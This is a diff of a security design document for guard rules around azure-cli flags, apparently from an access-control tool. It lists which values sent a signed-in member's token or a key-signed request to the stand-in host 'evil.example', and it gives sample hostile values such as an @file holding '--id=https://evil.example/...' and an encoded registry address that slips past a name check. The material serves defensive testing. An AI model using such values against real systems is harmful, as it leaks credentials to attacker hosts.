@@ -435,16 +435,19 @@ azure-cli 2.94.1 writes some values into the address it calls as typed, so a `/`
 
 What is left of each address is fixed, so a plain `/` in a resource ID or a type still ends at the same kind of object.
 
-**At every level, the member's token goes to Azure's own hosts alone.** Each of these sent it to `evil.example`, but for `--file-endpoint`, which failed first and is held with the others:
+**At every level, a value typed in one of these flags sends the member's token, or a request signed with an account's key, to Azure's own hosts alone.** The exception is a local `@<file>` at Standard and Admin: az reads flags and values from the file, and no rule here reads what is in it. `keyvault secret show @f`, with `--id=https://evil.example/...` in `f`, still sends a token there. Unheld, each of these sent the token to `evil.example`, except where its row says a signature:
 
 | Values | Rule |
 |---|---|
 | `keyvault ... --vault-name`, `--hsm-name`; `synapse ... --workspace-name`; `dls ... --account`, `-n` | A name: `/`, `?`, `#`, `%`, `\`, `@` and `:` are refused. |
 | `vm secret ... --keyvault` | A name or a resource ID: the same, but `/` is allowed and `..` is not. |
 | `keyvault <data commands> --id` | `runtime.flag_value_hosts`: `*.vault.azure.net` or `*.managedhsm.azure.net`. |
-| `storage ... --blob-endpoint`, `--queue-endpoint`, `--table-endpoint`, `--file-endpoint`, `--blob-url` | `*.core.windows.net` or `*.storage.azure.net`. |
+| `storage ... --blob-endpoint`, `--queue-endpoint`, `--table-endpoint`, `--blob-url` | `*.core.windows.net` or `*.storage.azure.net`. |
+| `storage account\|directory\|file\|share ... --file-endpoint`; `storage file upload --file-url` | The same. Both send the token only with `--auth-mode login` and `--enable-file-backup-request-intent` (or `--backup-intent`) together, so a run that changed one argument at a time missed them. |
 | `batch ... --account-endpoint`; `appconfig ... --endpoint`, `--src-endpoint`, `--dest-endpoint` | `*.batch.azure.com`; `*.azconfig.io`. |
 | `storage account encryption-scope list --marker` | `management.azure.com`: the marker is the next page's whole address. |
+| `storage logging\|metrics\|cors ... --service-endpoint` | `*.core.windows.net` or `*.storage.azure.net`. Sent a request signed with the account's key, which az fetches itself: not the key, not the token. |
+| `cosmosdb database\|collection ... --url-connection` | `*.documents.azure.com`. The same kind of signature. |
 | `acr manifest ... <registry address>`, given without a flag | Any word holding `.azurecr.io` is refused. This form skips the check `-r` makes of the name, so `'evil%2eexample\.azurecr.io/r'` went to `evil.example`. `-r <name> -n <repository>` does the same. |
 
 The cost at Standard: a storage account behind the member's own domain, the Azurite emulator by endpoint, and a sovereign cloud's hosts are refused. `--connection-string` still reaches the first two; it sends only what the caller put in it. Pill's proxy does not do this job: it does not hold a call on the member's own machine, and it names `*.scm.azurewebsites.net`, where anyone can have a site.
@@ -459,7 +462,8 @@ What this does not show:
 
 - One argument was changed at a time, and a command that stops early for want of another value was not followed further. Values inside JSON, a file or an encoded word were not tried, except the paging tokens below.
 - A value of exactly `..` is resolved away even where az escapes it, so `functionapp plan show -n ..` asks for the group's `Microsoft.Web` provider. It drops one part of the address and adds none; no listed command printed another resource by it.
-- `cosmosdb` commands that take `--url-connection`, or a hostile `--name`, sent a request signed with the account's key, not the key and not the token, to the host named. They are at Standard only and are not held here.
+- `cosmosdb database|collection` with a hostile `--name` and no `-g` builds a host from that name. az then fetches no key of its own, so what it signs with is a key the caller gave or configured. With `-g` it first asks Azure for that account's keys, and by the source stops when there is no such account. It is at Standard only and is not held here.
+- `storage remove|copy`, `storage blob sync` and `storage fs directory upload|download` take `--service-endpoint` too. They build the address they hand AzCopy without it: run with `evil.example` in it and a stand-in for AzCopy, each named the account's own address. So it is not held there.
 
 **One listed read sends a write of its own.** `account management-group list|show` first send `POST /subscriptions/<id>/providers/Microsoft.Management/register`, which registers the management groups service for the signed-in subscription, unless `--no-register` is given. `--subscription` picks which of the member's own subscriptions is registered: az refuses one they are not signed in to. Nothing else chooses the address, and the call makes, changes or deletes nothing else, so both stay listed.
 
